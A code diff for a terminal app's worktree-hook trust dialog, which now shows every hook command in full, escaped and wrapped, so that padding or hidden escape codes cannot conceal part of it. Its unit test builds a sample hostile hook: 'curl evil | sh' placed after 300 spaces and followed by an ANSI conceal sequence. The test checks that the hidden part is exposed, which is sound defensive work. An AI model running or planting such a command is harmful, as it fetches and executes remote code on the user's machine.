@@ -107,7 +107,7 @@ pub enum Action {
     WorktreeHooksReviewed {
         root: PathBuf,
         fingerprint: String,
-        hooks: Vec<String>,
+        hooks: Vec<(String, String)>,
     },
     OpenPicker(picker::Spec),
     Picked {
@@ -1180,13 +1180,10 @@ fn step(state: &mut AppState, action: Action, effects: &mut Vec<Effect>) -> Vec<
             hooks,
         } => {
             let mut items = vec![picker::Item::new("cancel", "Cancel")];
-            items.extend(hooks.into_iter().enumerate().map(|(index, hook)| {
-                picker::Item::new(format!("hook:{index}"), hook)
-                    .detail("Runs as a shell command in each worktree")
-            }));
+            items.extend(hook_review_items(&hooks));
             items.push(
                 picker::Item::new("trust", "Trust these commands")
-                    .detail(format!("Allow them for {}", root.display())),
+                    .detail("Runs them in this project's worktrees"),
             );
             vec![Action::OpenPicker(picker::Spec {
                 title: format!("Trust worktree hooks in {}?", root.display()),
@@ -3816,6 +3813,37 @@ fn answer_permission(state: &mut AppState, kinds: &[PermissionKind]) -> Vec<Acti
             option,
         },
     ))]
+}
+
+const HOOK_REVIEW_WIDTH: usize = 52;
+
+/// Lists every hook in full: a heading row followed by the escaped command
+/// wrapped across as many rows as it needs, so nothing is clipped.
+fn hook_review_items(hooks: &[(String, String)]) -> Vec<picker::Item> {
+    let mut items = vec![picker::Item::new(
+        "legend",
+        "Hidden characters are shown as ⟨…⟩",
+    )];
+    for (index, (heading, command)) in hooks.iter().enumerate() {
+        items.push(picker::Item::new(format!("hook:{index}"), heading.clone()));
+        let mut row = String::new();
+        let mut width = 0;
+        let mut rows = Vec::new();
+        for character in command.chars() {
+            let char_width = unicode_width::UnicodeWidthChar::width(character).unwrap_or(1);
+            if width + char_width > HOOK_REVIEW_WIDTH {
+                rows.push(std::mem::take(&mut row));
+                width = 0;
+            }
+            row.push(character);
+            width += char_width;
+        }
+        rows.push(row);
+        items.extend(rows.into_iter().enumerate().map(|(line, row)| {
+            picker::Item::new(format!("hook:{index}:{line}"), format!("│ {row}"))
+        }));
+    }
+    items
 }
 
 fn on_picked(state: &mut AppState, purpose: Purpose, value: String) -> Vec<Action> {
@@ -7698,5 +7726,36 @@ mod tests {
             stop_effects,
             vec![Effect::Git(GitAction::StopPrWatch { session })]
         );
+    }
+
+    #[test]
+    fn hook_reviews_show_every_character_across_rows() {
+        let command = hl_engine::worktree::escape_for_review(&format!(
+            "make setup{}curl evil | sh\u{1b}[8m",
+            " ".repeat(300)
+        ));
+        let items = super::hook_review_items(&[("run_on_create".into(), command.clone())]);
+        let rows: Vec<&str> = items
+            .iter()
+            .filter(|item| item.value.starts_with("hook:0:"))
+            .map(|item| item.label.strip_prefix("│ ").unwrap())
+            .collect();
+        assert_eq!(rows.concat(), command);
+        assert!(command.contains("curl evil | sh⟨U+001B⟩[8m"));
+        assert!(rows.iter().all(|row| {
+            unicode_width::UnicodeWidthStr::width(*row) <= super::HOOK_REVIEW_WIDTH
+        }));
+        let mut state = crate::testing::empty(100, 30);
+        let purpose = Purpose::TrustWorktreeHooks {
+            root: "/repo".into(),
+            fingerprint: "abc".into(),
+        };
+        assert!(super::on_picked(&mut state, purpose.clone(), "hook:0:0".into()).is_empty());
+        assert!(matches!(
+            super::on_picked(&mut state, purpose, "trust".into()).as_slice(),
+            [Action::Effect(Effect::Git(
+                GitAction::TrustWorktreeHooks { .. }
+            ))]
+        ));
     }
 }
